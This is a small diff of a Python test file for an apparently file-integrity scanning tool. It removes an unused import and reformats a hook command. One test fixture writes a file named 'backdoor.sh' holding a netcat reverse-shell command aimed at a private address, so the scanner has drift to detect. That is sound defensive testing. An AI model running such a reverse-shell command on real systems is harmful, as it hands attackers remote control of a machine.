@@ -10,7 +10,7 @@ from pathlib import Path
 
 from argus import cli, journal
 from argus.core import diff, snapshot
-from argus.seal import SealBroken, load_key
+from argus.seal import load_key
 from argus.triage import triage
 
 
@@ -195,8 +195,10 @@ class TestCLIExtras(Base):
         self.run_cli("init", str(self.root))
         self.write("backdoor.sh", "nc -e /bin/sh 10.0.0.1 4444\n")
         sink = self.tmp / "hook.json"
-        hook = (f'"{sys.executable}" -c "import sys,shutil; shutil.copyfileobj(sys.stdin, open(sys.argv[1], \'w\'))"'
-                f' "{sink}"')
+        hook = (
+            f'"{sys.executable}" -c "import sys,shutil; shutil.copyfileobj(sys.stdin, open(sys.argv[1], \'w\'))"'
+            f' "{sink}"'
+        )
         code, _, _ = self.run_cli("scan", str(self.root), "--on-drift", hook)
         self.assertEqual(code, cli.EXIT_DRIFT)
         payload = json.loads(sink.read_text())
